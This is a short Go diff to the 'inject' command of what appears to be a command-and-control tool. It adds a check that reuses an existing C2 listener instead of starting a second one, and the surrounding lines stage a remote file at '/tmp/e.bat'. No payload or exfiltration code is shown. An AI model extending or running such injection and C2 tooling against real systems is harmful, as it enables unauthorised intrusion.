@@ -240,8 +240,14 @@ func cmdInject(args []string) {
 		return
 	}
 	if !c2ListenerActive {
-		go cmdListenC2(ip, port)
-		time.Sleep(300 * time.Millisecond)
+		probe, perr := net.Listen("tcp", net.JoinHostPort(ip, strconv.Itoa(port)))
+		if perr != nil {
+			info("inject: listener %s:%d already running; using it", ip, port)
+		} else {
+			probe.Close()
+			go cmdListenC2(ip, port)
+			time.Sleep(300 * time.Millisecond)
+		}
 	}
 	exe := mustExe()
 	remote := "/tmp/e.bat"
